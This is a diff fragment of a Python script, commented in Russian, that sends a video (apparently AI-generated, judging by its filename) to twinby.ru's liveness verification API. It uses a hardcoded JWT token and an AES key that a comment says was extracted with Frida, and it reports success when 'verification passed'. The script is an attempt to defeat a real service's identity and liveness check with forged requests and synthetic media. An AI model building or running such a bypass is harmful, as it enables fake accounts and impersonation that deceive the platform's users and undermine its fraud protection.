@@ -2,7 +2,6 @@ import os
 import time
 import struct
 import uuid
-import base64
 import requests
 from Crypto.Cipher import AES
 
@@ -11,7 +10,7 @@ JWT_TOKEN = "eyJhbGciOiJFUzI1NiIsImtpZCI6InQwaFVEaGgwbFYxK285SWhiaTJoQlZ1QnEzeUF
 VIDEO_FILE = "grok-video-2a8a2b9f-6a6d-4ee1-9c82-7d9f3e5ed7c9.mp4"
 API_URL = "https://twinby.ru/api/photo/liveness/v2"
 
-# Ключ, который мы поймали через Frida
+# Ключ, который мы поймали через Frida (уже проверено, сервер отвечает 422)
 AES_KEY = bytes.fromhex("239efa9b23f8e3372f91741687a22c33")
 
 def generate_twpd():
@@ -65,9 +64,9 @@ def main():
         if resp.status_code < 400:
             print("\n[✅] УСПЕХ! Верификация пройдена!")
         elif resp.status_code == 422:
-            print("\n[❌] Ошибка 422. Значит, twpd неверный (не тот ключ, не тот формат или не тот заголовок).")
+            print("\n[❌] Ошибка 422. TWPD неверный (не тот ключ/формат).")
         else:
-            print("\n[⚠️] Другая ошибка. Возможно, проблема в самом видео (Bad video) или токен протух.")
+            print("\n[⚠️] Другая ошибка (Bad video или протух токен).")
             
     except Exception as e:
         print(f"[-] Ошибка сети: {e}")
